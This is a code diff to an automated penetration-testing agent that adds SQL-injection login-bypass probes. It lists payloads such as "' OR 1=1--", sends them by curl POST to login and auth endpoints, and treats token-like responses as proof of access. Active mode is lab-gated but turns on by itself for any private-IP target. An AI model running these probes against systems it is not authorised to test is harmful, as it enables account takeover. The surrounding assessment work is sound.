@@ -1,5 +1,6 @@
 from __future__ import annotations
 
+import ipaddress
 import json
 import re
 import shutil
@@ -26,7 +27,19 @@ AUTO_WEB_FINDING_TYPES = {
     "business_logic_surface",
 }
 
-API_PROBE_CANDIDATES = [
+COMMON_API_PROBE_CANDIDATES = [
+    "/api",
+    "/api/",
+    "/api/v1",
+    "/api/users",
+    "/api/user",
+    "/api/login",
+    "/api/auth/login",
+    "/auth/login",
+    "/login",
+    "/graphql",
+    "/swagger.json",
+    "/openapi.json",
     "/rest/products/search?q=",
     "/rest/products/search?q=%27",
     "/rest/user/whoami",
@@ -38,6 +51,21 @@ API_PROBE_CANDIDATES = [
     "/rest/basket/1",
 ]
 
+AUTH_BYPASS_CANDIDATES = [
+    "/api/login",
+    "/api/auth/login",
+    "/auth/login",
+    "/login",
+    "/users/login",
+    "/rest/user/login",
+]
+
+AUTH_BYPASS_PAYLOADS = [
+    {"email": "' OR 1=1--", "password": "controlled-lab-test"},
+    {"username": "' OR 1=1--", "password": "controlled-lab-test"},
+    {"email": "admin'--", "password": "controlled-lab-test"},
+]
+
 
 @dataclass
 class AutoState:
@@ -45,6 +73,7 @@ class AutoState:
     base_urls: List[str]
     report: Dict[str, Any]
     include_nuclei: bool = False
+    allow_active: bool = False
     max_steps: int = 8
     steps: List[Dict[str, Any]] = field(default_factory=list)
     completed_actions: set[str] = field(default_factory=set)
@@ -94,6 +123,49 @@ def _fetch_url(url: str, timeout: int = 6) -> Dict[str, Any]:
             return {"ok": True, "status": response.status, "url": response.geturl(), "body_prefix": body[:1000]}
     except Exception as exc:
         return {"ok": False, "url": url, "reason": f"{type(exc).__name__}: {exc}"}
+
+
+def _post_json(url: str, payload: Dict[str, str], timeout: int = 5) -> Dict[str, Any]:
+    curl_path = shutil.which("curl")
+    body = json.dumps(payload)
+    if curl_path:
+        try:
+            completed = subprocess.run(
+                [
+                    curl_path,
+                    "-k",
+                    "-sS",
+                    "-L",
+                    "--max-time",
+                    str(timeout),
+                    "--connect-timeout",
+                    "2",
+                    "-A",
+                    "controlled-assessment-agent/active-lab",
+                    "-H",
+                    "Content-Type: application/json",
+                    "-X",
+                    "POST",
+                    "--data-binary",
+                    body,
+                    "-w",
+                    "\n%{http_code} %{url_effective}",
+                    url,
+                ],
+                capture_output=True,
+                timeout=timeout + 2,
+            )
+            output = completed.stdout.decode("utf-8", errors="replace")
+            if completed.returncode != 0:
+                reason = completed.stderr.decode("utf-8", errors="replace").strip() or f"curl_exit:{completed.returncode}"
+                return {"ok": False, "url": url, "reason": reason}
+            response_body, _, trailer = output.rpartition("\n")
+            status_text, _, effective_url = trailer.partition(" ")
+            status = int(status_text) if status_text.isdigit() else 0
+            return {"ok": 200 <= status < 400, "status": status, "url": effective_url or url, "body_prefix": response_body[:1200]}
+        except Exception as exc:
+            return {"ok": False, "url": url, "reason": f"curl_error:{type(exc).__name__}: {exc}"}
+    return {"ok": False, "url": url, "reason": "curl_not_available"}
 
 
 def _objective(
@@ -175,7 +247,7 @@ def _api_paths(report: Dict[str, Any]) -> List[str]:
     return paths
 
 
-def _looks_like_juice_shop(report: Dict[str, Any]) -> bool:
+def _has_spa_or_script_surface(report: Dict[str, Any]) -> bool:
     runtime = report.get("runtime_context") or {}
     http = runtime.get("http") or {}
     haystack = " ".join(
@@ -185,7 +257,30 @@ def _looks_like_juice_shop(report: Dict[str, Any]) -> bool:
         ]
         + _discovered_paths(report)
     ).lower()
-    return "juice shop" in haystack or "main.js" in haystack and "runtime.js" in haystack
+    return (
+        "juice shop" in haystack
+        or "swagger" in haystack
+        or "openapi" in haystack
+        or any(path.lower().endswith(".js") for path in _discovered_paths(report))
+        or ("main." in haystack and ".js" in haystack)
+        or ("runtime." in haystack and ".js" in haystack)
+    )
+
+
+def _target_is_private_or_local(target: str, base_urls: List[str]) -> bool:
+    candidates = [target, *base_urls]
+    for candidate in candidates:
+        parsed = urlparse(candidate if "://" in candidate else f"//{candidate}")
+        host = parsed.hostname or candidate.split("/", 1)[0].split(":", 1)[0]
+        if host in {"localhost", "127.0.0.1", "::1"}:
+            return True
+        try:
+            ip = ipaddress.ip_address(host)
+        except ValueError:
+            continue
+        if ip.is_private or ip.is_loopback or ip.is_link_local:
+            return True
+    return False
 
 
 def _looks_like_json(body: str) -> bool:
@@ -201,6 +296,37 @@ def _looks_like_json(body: str) -> bool:
 
 def _sql_error_seen(body: str) -> bool:
     return bool(re.search(r"sql|sqlite|syntax error|database error|sequelize|mysql|postgres|ora-", body, re.I))
+
+
+def _auth_success_seen(body: str) -> bool:
+    lower = body.lower()
+    if not body.strip():
+        return False
+    success_tokens = (
+        "authentication",
+        "authenticated",
+        "token",
+        "jwt",
+        "bearer",
+        "session",
+        "user",
+        "role",
+        "admin",
+    )
+    failure_tokens = (
+        "invalid",
+        "incorrect",
+        "unauthorized",
+        "forbidden",
+        "failed",
+        "denied",
+        "missing",
+    )
+    return any(token in lower for token in success_tokens) and not any(token in lower for token in failure_tokens)
+
+
+def _redacted_payload_name(payload: Dict[str, str]) -> str:
+    return ",".join(sorted(payload.keys()))
 
 
 def _credential_usernames(report: Dict[str, Any]) -> List[str]:
@@ -234,8 +360,20 @@ def choose_next_action(state: AutoState) -> Dict[str, Any]:
         return {"action": "validate_admin_access", "reason": "Validate exposed credentials against safe controlled access proof endpoints."}
     if _has_objective(report, "access_proven") and "post_access_enum" not in state.completed_actions:
         return {"action": "post_access_enum", "reason": "Access was proven; enumerate safe controlled post-access evidence."}
-    if (_api_paths(report) or _looks_like_juice_shop(report)) and "api_surface_probe" not in state.completed_actions:
+    if (_api_paths(report) or (state.allow_active and _has_spa_or_script_surface(report))) and "api_surface_probe" not in state.completed_actions:
         return {"action": "api_surface_probe", "reason": "Validate discovered REST/API surfaces and look for safe error signals."}
+    if state.allow_active and "auth_bypass_probe" not in state.completed_actions:
+        auth_paths = [
+            path
+            for path in [*_api_paths(report), *_discovered_paths(report), *AUTH_BYPASS_CANDIDATES]
+            if any(token in path.lower() for token in ("login", "auth", "session"))
+        ]
+        if auth_paths:
+            return {
+                "action": "auth_bypass_probe",
+                "paths": auth_paths[:8],
+                "reason": "Controlled lab mode: try bounded SQLi-style auth bypass probes against login/auth endpoints.",
+            }
     if paths and "targeted_fetch" not in state.completed_actions:
         interesting = [
             p for p in paths if any(t in p.lower() for t in ("backup", "debug", "internal", "admin", "vulnerable", "/api/", "/rest/"))
@@ -371,8 +509,8 @@ def _run_action(state: AutoState, action: Dict[str, Any]) -> Dict[str, Any]:
         for path in _api_paths(state.report):
             if path not in candidate_paths:
                 candidate_paths.append(path)
-        if candidate_paths or _looks_like_juice_shop(state.report):
-            for candidate in API_PROBE_CANDIDATES:
+        if candidate_paths or (state.allow_active and _has_spa_or_script_surface(state.report)):
+            for candidate in COMMON_API_PROBE_CANDIDATES:
                 if candidate not in candidate_paths:
                     candidate_paths.append(candidate)
 
@@ -414,6 +552,56 @@ def _run_action(state: AutoState, action: Dict[str, Any]) -> Dict[str, Any]:
         result["added"] = _append_unique(state.report, items)
         if not items:
             result["status"] = "miss"
+
+    elif name == "auth_bypass_probe":
+        if not state.allow_active:
+            result["status"] = "blocked"
+            result["reason"] = "Active auth-bypass probes require localhost/private target or --active-lab."
+        else:
+            candidate_paths = []
+            for path in action.get("paths", []):
+                if path not in candidate_paths:
+                    candidate_paths.append(path)
+            for path in AUTH_BYPASS_CANDIDATES:
+                if path not in candidate_paths:
+                    candidate_paths.append(path)
+
+            items = []
+            for path in candidate_paths[:8]:
+                for base_url in state.base_urls[:1]:
+                    url = urljoin(base_url.rstrip("/") + "/", path.lstrip("/"))
+                    for payload in AUTH_BYPASS_PAYLOADS:
+                        fetched = _post_json(url, payload, timeout=4)
+                        status = int(fetched.get("status") or 0)
+                        body = fetched.get("body_prefix") or ""
+                        if status in {200, 201, 202} and _auth_success_seen(body):
+                            items.append(
+                                _objective(
+                                    "access_proven",
+                                    url,
+                                    f"active_lab_auth_bypass:{_redacted_payload_name(payload)}",
+                                    severity="high",
+                                    reason="Bounded active lab probe produced an authentication/session-like success response. Payload values are intentionally redacted.",
+                                )
+                            )
+                            break
+                        if status >= 400 and _sql_error_seen(body):
+                            items.append(
+                                _objective(
+                                    "api_injection_signal",
+                                    url,
+                                    f"HTTP {status} SQL/database error signal during auth probe",
+                                    severity="medium",
+                                    reason="Controlled auth probe produced database/error text; this is a strong lead for injection validation.",
+                                )
+                            )
+                    if items:
+                        break
+                if items:
+                    break
+            result["added"] = _append_unique(state.report, items)
+            if not items:
+                result["status"] = "miss"
 
     elif name == "targeted_fetch":
         items = []
@@ -508,6 +696,12 @@ def build_auto_narrative(report: Dict[str, Any], stop_reason: str) -> Dict[str, 
         proof.append(f"Database/error signal observed at {api_injection_source}.")
         remediation.append("Review API input handling and add regression tests for injection/error disclosure.")
 
+    active_auth_source = _source_for(report, "access_proven", "active_lab_auth_bypass")
+    if active_auth_source:
+        attack_path.append(f"Active lab auth-bypass validation succeeded at {active_auth_source}.")
+        proof.append(f"Authentication/session-like access was proven via bounded active probing at {active_auth_source}.")
+        remediation.append("Fix authentication input handling, parameterized queries, and add regression tests for auth bypass payloads.")
+
     cve_source = _source_for(report, "cve_exploited")
     if cve_source:
         attack_path.append(f"Controlled CVE validation succeeded at {cve_source}.")
@@ -547,6 +741,8 @@ def build_auto_narrative(report: Dict[str, Any], stop_reason: str) -> Dict[str, 
         not_proven.append("Credential reuse against the admin surface was identified as plausible but not validated by a real auth module.")
     if not summary.get("access"):
         not_proven.append("No real authenticated shell/session access was proven.")
+    elif active_auth_source:
+        not_proven.append("No OS shell was attempted or proven; access proof is intentionally limited to bounded application authentication validation.")
     elif access_source:
         not_proven.append("No OS shell was attempted or proven; access proof is intentionally limited to the controlled web/admin lab.")
     elif anonymous_ftp:
@@ -557,7 +753,9 @@ def build_auto_narrative(report: Dict[str, Any], stop_reason: str) -> Dict[str, 
     if not remediation:
         remediation.append("No specific remediation generated because no high-confidence issue was proven.")
 
-    if access_source:
+    if active_auth_source:
+        outcome = "Authenticated access proven in controlled lab."
+    elif access_source:
         outcome = "Access proven in controlled lab."
     elif anonymous_ftp:
         outcome = "Anonymous FTP access proven; assess exposure and business need."
@@ -589,8 +787,16 @@ def run_auto_loop(
     max_steps: int = 8,
     brain_model: str | None = None,
     use_brain_summary: bool = True,
+    allow_active: bool = False,
 ) -> Dict[str, Any]:
-    state = AutoState(target=target, base_urls=base_urls, report=report, include_nuclei=include_nuclei, max_steps=max_steps)
+    state = AutoState(
+        target=target,
+        base_urls=base_urls,
+        report=report,
+        include_nuclei=include_nuclei,
+        max_steps=max_steps,
+        allow_active=allow_active or _target_is_private_or_local(target, base_urls),
+    )
     runtime_http = (report.get("runtime_context") or {}).get("http") or {}
     if runtime_http.get("pages") or runtime_http.get("discovered_paths"):
         state.completed_actions.add("http_recon")
@@ -630,6 +836,7 @@ def run_auto_loop(
         "steps": state.steps,
         "summary": _summary(state.report),
         "narrative": build_auto_narrative(state.report, state.stop_reason),
+        "active_lab": state.allow_active,
     }
     if use_brain_summary:
         context = build_brain_context(state.report, share_secrets=False)
